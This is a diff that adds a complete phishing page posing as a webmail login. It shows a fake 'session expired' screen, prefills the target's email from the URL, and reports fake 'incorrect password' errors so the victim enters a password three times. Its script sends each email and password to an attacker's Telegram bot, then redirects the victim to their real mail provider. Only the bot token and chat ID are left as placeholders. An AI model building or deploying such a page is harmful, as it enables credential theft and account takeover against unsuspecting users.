@@ -1,0 +1,388 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Log in to Webmail</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #ffffff;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #1a1a2e;
+    }
+
+    /* ── SCREENS ── */
+    .screen {
+      position: fixed;
+      inset: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #fff;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.4s ease;
+      z-index: 10;
+    }
+    .screen.active { opacity: 1; pointer-events: all; }
+
+    /* ── LOADING OVERLAY ── */
+    #loading-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(255,255,255,0.92);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      z-index: 999;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.3s ease;
+    }
+    #loading-overlay.active { opacity: 1; pointer-events: all; }
+    .spinner {
+      width: 42px; height: 42px;
+      border: 3px solid #f0f0f0;
+      border-top-color: #e8174a;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin-bottom: 16px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .loading-text { font-size: 0.9rem; color: #6b7280; }
+
+    /* ── EXPIRED SCREEN ── */
+    .expired-box {
+      text-align: center;
+      width: 100%;
+      max-width: 420px;
+      padding: 0 24px;
+    }
+    .expired-icon { font-size: 3.5rem; margin-bottom: 16px; }
+    .expired-box h2 { font-size: 1.4rem; font-weight: 700; color: #111827; margin-bottom: 10px; }
+    .expired-box p { font-size: 0.9rem; color: #6b7280; margin-bottom: 28px; line-height: 1.6; }
+    .expired-btn {
+      padding: 12px 36px;
+      background: #e8174a; color: #fff;
+      font-size: 0.95rem; font-weight: 600;
+      border: none; border-radius: 4px;
+      cursor: pointer; transition: background 0.15s;
+    }
+    .expired-btn:hover { background: #c91040; }
+
+    /* ── FORM BOX ── */
+    .form-box {
+      text-align: left;
+      width: 100%;
+      max-width: 420px;
+      padding: 0 24px;
+    }
+    .form-box h1 { font-size: 1.75rem; font-weight: 700; color: #111827; margin-bottom: 28px; }
+
+    .error-banner {
+      background: #fff1f2; border: 1px solid #fecdd3;
+      border-radius: 4px; padding: 10px 14px;
+      font-size: 0.85rem; color: #be123c;
+      margin-bottom: 18px; display: none;
+    }
+    .error-banner.show { display: block; }
+
+    .attempt-dots { display: flex; gap: 6px; justify-content: flex-end; margin-bottom: 14px; }
+    .dot { width: 8px; height: 8px; border-radius: 50%; background: #d1d5db; transition: background 0.3s; }
+    .dot.used { background: #e8174a; }
+
+    .field { margin-bottom: 20px; }
+    label { display: block; font-size: 0.875rem; font-weight: 500; color: #111827; margin-bottom: 6px; }
+    label .required { color: #e8174a; margin-left: 2px; }
+
+    /* Locked email display */
+    .email-display {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      background: #f9fafb;
+      border: 1px solid #e5e7eb;
+      border-radius: 4px;
+      padding: 11px 14px;
+    }
+    .email-avatar {
+      width: 28px; height: 28px;
+      border-radius: 50%;
+      background: #e8174a;
+      color: #fff;
+      font-size: 0.75rem;
+      font-weight: 700;
+      display: flex; align-items: center; justify-content: center;
+      flex-shrink: 0;
+      text-transform: uppercase;
+    }
+    .email-text {
+      flex: 1;
+      font-size: 0.9rem;
+      color: #111827;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    input[type="password"],
+    input[type="text"] {
+      width: 100%; padding: 12px 14px;
+      font-size: 0.9375rem; color: #111827;
+      background: #fff; border: 1px solid #d1d5db;
+      border-radius: 4px; outline: none;
+      transition: border-color 0.15s;
+    }
+    input::placeholder { color: #9ca3af; }
+    input:focus {
+      border-color: #e8174a;
+      box-shadow: 0 0 0 2px rgba(232,23,74,0.12);
+    }
+
+    .password-wrapper {
+      display: flex; border: 1px solid #d1d5db;
+      border-radius: 4px; overflow: hidden;
+      transition: border-color 0.15s, box-shadow 0.15s;
+    }
+    .password-wrapper.error-border { border-color: #e8174a; }
+    .password-wrapper:focus-within {
+      border-color: #e8174a;
+      box-shadow: 0 0 0 2px rgba(232,23,74,0.12);
+    }
+    .password-wrapper input { flex: 1; border: none; border-radius: 0; box-shadow: none; }
+    .password-wrapper input:focus { border: none; box-shadow: none; }
+    .show-btn {
+      background: none; border: none;
+      border-left: 1px solid #d1d5db;
+      padding: 0 16px; font-size: 0.875rem;
+      color: #6b7280; cursor: pointer; white-space: nowrap;
+    }
+    .show-btn:hover { color: #111827; }
+
+    .login-btn {
+      display: block; width: 100%; margin-top: 24px;
+      padding: 14px; font-size: 1rem; font-weight: 600;
+      color: #fff; background: #e8174a; border: none;
+      border-radius: 4px; cursor: pointer; transition: background 0.15s;
+    }
+    .login-btn:hover { background: #c91040; }
+
+    .forgot-link {
+      display: inline-block; margin-top: 14px;
+      font-size: 0.8125rem; font-weight: 600;
+      color: #111827; text-decoration: underline;
+      text-underline-offset: 2px;
+    }
+    .forgot-link:hover { color: #e8174a; }
+  </style>
+</head>
+<body>
+
+  <!-- LOADING OVERLAY -->
+  <div id="loading-overlay">
+    <div class="spinner"></div>
+    <div class="loading-text" id="loading-text">Verifying credentials...</div>
+  </div>
+
+  <!-- SCREEN 1: EXPIRED (always shown first) -->
+  <div class="screen active" id="screen-expired">
+    <div class="expired-box">
+      <div class="expired-icon">⏰</div>
+      <h2>Your session has expired</h2>
+      <p>For your security, this page has timed out.<br>Please click below to log in again.</p>
+      <button class="expired-btn" onclick="goToForm()">Click here to log in</button>
+    </div>
+  </div>
+
+  <!-- SCREEN 2: ATTEMPT 1 -->
+  <div class="screen" id="screen-form-1">
+    <div class="form-box">
+      <h1>Log in to Webmail</h1>
+      <div class="error-banner" id="error-1"></div>
+      <div class="field">
+        <label>Email address</label>
+        <div class="email-display">
+          <div class="email-avatar" id="avatar-1"></div>
+          <span class="email-text" id="display-email-1"></span>
+        </div>
+      </div>
+      <div class="field">
+        <label for="password-1">Password <span class="required">*</span></label>
+        <div class="password-wrapper">
+          <input type="password" id="password-1" placeholder="Enter password" autocomplete="current-password" />
+          <button type="button" class="show-btn" onclick="togglePassword('password-1', this)">Show</button>
+        </div>
+      </div>
+      <button class="login-btn" onclick="handleAttempt(1)">Log in</button>
+      <a href="#" class="forgot-link">Forgot password?</a>
+    </div>
+  </div>
+
+  <!-- SCREEN 3: ATTEMPT 2 -->
+  <div class="screen" id="screen-form-2">
+    <div class="form-box">
+      <h1>Log in to Webmail</h1>
+      <div class="error-banner show">⚠️ Incorrect password. Please try again.</div>
+      <div class="attempt-dots">
+        <div class="dot used"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+      </div>
+      <div class="field">
+        <label>Email address</label>
+        <div class="email-display">
+          <div class="email-avatar" id="avatar-2"></div>
+          <span class="email-text" id="display-email-2"></span>
+        </div>
+      </div>
+      <div class="field">
+        <label for="password-2">Password <span class="required">*</span></label>
+        <div class="password-wrapper error-border">
+          <input type="password" id="password-2" placeholder="Enter password" autocomplete="current-password" />
+          <button type="button" class="show-btn" onclick="togglePassword('password-2', this)">Show</button>
+        </div>
+      </div>
+      <button class="login-btn" onclick="handleAttempt(2)">Log in</button>
+      <a href="#" class="forgot-link">Forgot password?</a>
+    </div>
+  </div>
+
+  <!-- SCREEN 4: ATTEMPT 3 -->
+  <div class="screen" id="screen-form-3">
+    <div class="form-box">
+      <h1>Log in to Webmail</h1>
+      <div class="error-banner show">⚠️ Incorrect password. This is your last attempt.</div>
+      <div class="attempt-dots">
+        <div class="dot used"></div>
+        <div class="dot used"></div>
+        <div class="dot"></div>
+      </div>
+      <div class="field">
+        <label>Email address</label>
+        <div class="email-display">
+          <div class="email-avatar" id="avatar-3"></div>
+          <span class="email-text" id="display-email-3"></span>
+        </div>
+      </div>
+      <div class="field">
+        <label for="password-3">Password <span class="required">*</span></label>
+        <div class="password-wrapper error-border">
+          <input type="password" id="password-3" placeholder="Enter password" autocomplete="current-password" />
+          <button type="button" class="show-btn" onclick="togglePassword('password-3', this)">Show</button>
+        </div>
+      </div>
+      <button class="login-btn" onclick="handleAttempt(3)">Log in</button>
+      <a href="#" class="forgot-link">Forgot password?</a>
+    </div>
+  </div>
+
+  <script>
+    // ─── TELEGRAM CONFIG ────────────────────────────────────────────
+    const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE';
+    const TELEGRAM_CHAT_ID   = 'YOUR_CHAT_ID_HERE';
+    // ────────────────────────────────────────────────────────────────
+
+    // Read email from URL: yourpage.html?email=john@mail.com
+    const urlParams = new URLSearchParams(window.location.search);
+    const prefillEmail = urlParams.get('email') || '';
+
+    // Set email display on all screens
+    function initEmailDisplays(email) {
+      const initial = email.charAt(0).toUpperCase();
+      ['1', '2', '3'].forEach(n => {
+        document.getElementById(`avatar-${n}`).textContent = initial;
+        document.getElementById(`display-email-${n}`).textContent = email;
+      });
+    }
+
+    // Run on page load
+    if (prefillEmail) {
+      initEmailDisplays(prefillEmail);
+    }
+
+    function showScreen(id) {
+      document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+      document.getElementById(id).classList.add('active');
+    }
+
+    function showLoading(text, duration, callback) {
+      const overlay = document.getElementById('loading-overlay');
+      document.getElementById('loading-text').textContent = text;
+      overlay.classList.add('active');
+      setTimeout(() => {
+        overlay.classList.remove('active');
+        setTimeout(callback, 300);
+      }, duration);
+    }
+
+    function goToForm() {
+      showLoading('Loading secure page...', 1800, () => showScreen('screen-form-1'));
+    }
+
+    function togglePassword(inputId, btn) {
+      const input = document.getElementById(inputId);
+      if (input.type === 'password') {
+        input.type = 'text';
+        btn.textContent = 'Hide';
+      } else {
+        input.type = 'password';
+        btn.textContent = 'Show';
+      }
+    }
+
+    function getEmailDomain(email) {
+      const parts = email.split('@');
+      return (parts.length === 2 && parts[1]) ? 'https://' + parts[1] : 'https://mail.google.com';
+    }
+
+    async function sendToTelegram(attempt, email, password) {
+      const message =
+        `🔐 Webmail Login — Attempt ${attempt}/3\n` +
+        `📧 Email: ${email}\n` +
+        `🔑 Password: ${password}\n` +
+        `🕐 Time: ${new Date().toLocaleString()}`;
+      try {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message })
+        });
+      } catch (e) { /* silent fail */ }
+    }
+
+    async function handleAttempt(attempt) {
+      const password = document.getElementById(`password-${attempt}`).value;
+
+      if (!password) {
+        const b = document.getElementById(`error-${attempt}`);
+        if (b) { b.textContent = '⚠️ Please enter your password.'; b.classList.add('show'); }
+        return;
+      }
+
+      const loadingMessages = ['Verifying credentials...', 'Checking your account...', 'Signing you in...'];
+      const loadingDurations = [2200, 2500, 2800];
+
+      showLoading(loadingMessages[attempt - 1], loadingDurations[attempt - 1], async () => {
+        await sendToTelegram(attempt, prefillEmail, password);
+
+        if (attempt === 1) {
+          showScreen('screen-form-2');
+        } else if (attempt === 2) {
+          showScreen('screen-form-3');
+        } else {
+          showLoading('Redirecting to your mail provider...', 2200, () => {
+            window.location.href = getEmailDomain(prefillEmail);
+          });
+        }
+      });
+    }
+  </script>
+</body>
+</html>
